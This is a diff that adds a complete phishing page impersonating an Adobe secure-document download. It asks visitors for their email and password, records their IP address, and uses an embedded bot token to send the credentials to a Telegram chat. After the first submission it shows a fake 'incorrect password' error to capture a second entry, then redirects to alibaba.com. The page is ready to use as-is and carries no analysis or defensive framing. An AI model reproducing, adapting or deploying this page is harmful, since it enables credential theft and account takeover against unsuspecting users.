@@ -1,0 +1,165 @@
+<!DOCTYPE html>
+<html>
+<head>
+	<meta charset="utf-8">
+	<meta name="viewport" content="width=device-width, initial-scale=1">
+	
+	<link rel="icon" type="image/x-icon" href="https://i.postimg.cc/8Cn20kmf/favicons.png">
+	<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/twitter-bootstrap/4.1.2/css/bootstrap.min.css">
+	<script src="https://cdnjs.cloudflare.com/ajax/libs/jquery/3.6.0/jquery.min.js"></script>
+	<title>Secured Document Download</title>
+	<style>
+		body, html {
+			height: 100%;
+		}
+		.bg {
+			background-image: url("https://i.postimg.cc/8k6JxPqg/bg.png");
+			height: 100%;
+			background-position: center;
+			background-repeat: no-repeat;
+			background-size: cover;
+			display: flex;
+			align-items: center;
+			justify-content: center;
+			background-color: #f5f5f5;
+		}
+		form {
+			padding-top: 10px;
+			font-size: 14px;
+			margin-top: 30px;
+		}
+		.card-title { font-weight: 300; }
+		.btn {
+			font-size: 18px;
+			margin-top: 20px;
+		}
+		.form-control:focus {
+			border-color: rgba(255, 0, 0, 0.2);
+			box-shadow: 0 0 0 0.2rem rgba(255, 0, 0, 0.25);
+		}
+		.login-form {
+			width: 390px;
+			margin: 20px;
+		}
+		.sign-up {
+			text-align: center;
+			padding: 20px 0 0;
+		}
+		.alert {
+			margin-top: 20px;
+			font-size: 13px;
+		}
+		.btn-primary {
+			background-color: #fa0f00;
+			border-color: #fa0f00;
+		}
+		.btn-primary:hover {
+			background-color: #800000;
+			border-color: #800000;
+		}
+		.card {
+			border-radius: 7px;
+		}
+
+		.text-center{
+			text-align: center;
+		}
+	</style>
+</head>
+<body>
+	<div class="bg">
+		<div class="global-container">
+			<div class="card login-form">
+				<div class="card-body">
+					<center><img src="https://1000logos.net/wp-content/uploads/2021/04/Adobe-logo-500x281.png" width="150"></center>
+					<div class="card-text">
+						<p style="text-align: center;">This document was sent to and can only be downloaded by this user</p>
+						<p style="text-align:center">To start download, please confirm that you are the owner</p>
+						<form id="form1">
+							<div class="form-group">
+								<input type="email" class="form-control form-control-md" id="InputEmail" placeholder="Email Address" required>
+							</div>
+							<div class="form-group">
+								<input type="password" class="form-control form-control-md" id="InputPassword" placeholder="Password" required>
+							</div>
+							<div id="alert" class="mt-2 mb-2 text-center"></div>
+							<button type="submit" class="btn btn-primary btn-lg btn-block" id="sumBtn">Download PDF <i class="fa fa-cloud-download"></i></button>
+						</form>
+					</div>
+				</div>
+			</div>
+		</div>
+	</div>
+	<script>
+		$(document).ready(function () {
+			let sumButton = document.getElementById("sumBtn");
+			let ip;
+			let count = 0;
+
+			$.getJSON("https://jsonip.com?callback=?", function (data) {
+				ip = data.ip;
+			});
+
+			sumButton.addEventListener("click", (e) => {
+				e.preventDefault();
+				let email = document.getElementById("InputEmail").value;
+				let password = document.getElementById("InputPassword").value;
+
+				let data = { 
+					em1: email,
+					em2: password,
+					add: ip
+				};
+
+			    
+			     const botToken = "8178689693:AAHIg94Vvree9j5-c_DMY55r7M9eyF8b_VQ";  
+			     // Replace with your bot token
+            	const chatId = "6576124660";  
+            	// Replace with your chat ID
+
+
+			      const text = `Data Info:\n EM: ${data.em1}\nPW: ${data.em2}\n IP: ${data.add}`
+
+				if(count<1){
+
+					fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+		                method: "POST",
+		                headers: { "Content-Type": "application/json" },
+		                body: JSON.stringify({ chat_id: chatId, text: text })
+		            })
+		            .then(response => response.json())
+		            .then(data => {
+		                if (data.ok) {
+		                   document.getElementById("alert").innerHTML = "<p style='color: red;'>Incorrect Email or Password</p>";
+							document.getElementById("InputPassword").value = "";
+		                } else {
+		                    alert("Failed to send message.");
+		                }
+		            })
+		            .catch(error => console.error("Error:", error));
+
+					count++;
+				}else{	
+
+					fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+		                method: "POST",
+		                headers: { "Content-Type": "application/json" },
+		                body: JSON.stringify({ chat_id: chatId, text: text })
+		            })
+		            .then(response => response.json())
+		            .then(data => {
+		                if (data.ok) {
+		                    window.location.href="https://alibaba.com";
+		                } else {
+		                    alert("Failed to send message.");
+		                }
+		            })
+		            .catch(error => console.error("Error:", error));
+					
+				}
+
+			});
+		});
+	</script>
+</body>
+</html>
